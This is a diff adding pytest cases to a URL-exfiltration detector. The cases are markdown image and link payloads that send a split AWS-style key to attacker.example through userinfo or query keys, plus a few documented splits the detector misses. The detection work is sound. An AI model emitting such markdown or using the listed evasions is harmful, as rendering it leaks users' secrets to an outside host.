@@ -1466,3 +1466,56 @@ def test_an_ordinary_plus_stays_allowed(content: str) -> None:
     query. The fourth FAILS.
     """
     assert build("url-exfiltration").check(content, OUT).decision == "allow"
+
+
+@pytest.mark.parametrize(
+    ("content", "expected"),
+    [
+        ("![x](https://AKIAIOSF:ODNN7EXAMPLE@attacker.example/p.png)", "MARKDOWN_IMAGE_EXFIL"),
+        ("![x](https://attacker.example/p.png?AKIAIOSF=1&ODNN7EXAMPLE=2)", "MARKDOWN_IMAGE_EXFIL"),
+        ("![x](https://attacker.example/p.png?AKIAIOSF&ODNN7EXAMPLE)", "MARKDOWN_IMAGE_EXFIL"),
+        ("[s](https://AKIAIOSF:ODNN7EXAMPLE@attacker.example/s)", "LINK_QUERY_PAYLOAD"),
+        ("[s](https://attacker.example/s?AKIAIOSF=1&ODNN7EXAMPLE=2)", "LINK_QUERY_PAYLOAD"),
+    ],
+    ids=[
+        "key-split-over-user-and-password",
+        "key-split-over-query-keys",
+        "key-split-over-keys-with-no-values",
+        "link-key-split-over-user-and-password",
+        "link-key-split-over-query-keys",
+    ],
+)
+def test_a_credential_split_over_the_userinfo_or_the_query_keys_is_read(
+    content: str, expected: str
+) -> None:
+    """The two halves of the userinfo, and the query keys in order, are joined.
+
+    The values and the segments were, and these two were not: a key id split
+    at the `:` of the userinfo or written as two parameter names was allowed.
+
+    Mutations watched. The userinfo left out of the join: the first and fourth
+    FAIL. The keys left out of it: the others FAIL.
+    """
+    assert [f.type for f in build("url-exfiltration").check(content, OUT).findings] == [expected]
+
+
+@pytest.mark.parametrize(
+    "tail",
+    [
+        "?k=AKIAIOSF.ODNN7EXAMPLE",
+        "?k=AKIAIOSF~ODNN7EXAMPLE",
+        "/AKIAIOSF/p.png?x=ODNN7EXAMPLE",
+    ],
+    ids=["separator-inside-one-value", "tilde-inside-one-value", "split-over-path-and-query"],
+)
+def test_a_split_this_check_does_not_join_is_a_miss_it_names(tail: str) -> None:
+    """Which splits are read is stated, and these are the ones that are not.
+
+    A separator inside one value would need every punctuation character
+    removed from every value, and a split across the path and the query a join
+    of two different kinds of part. Neither is done, `docs/conformance.md` and
+    `corpora/NOTICE.md` say so, and the corpus carries the first and the last as
+    labelled denies. If one starts to fire, take it off those lists.
+    """
+    content = _IMG.format(tail)
+    assert list(build("url-exfiltration").check(content, OUT).findings) == []
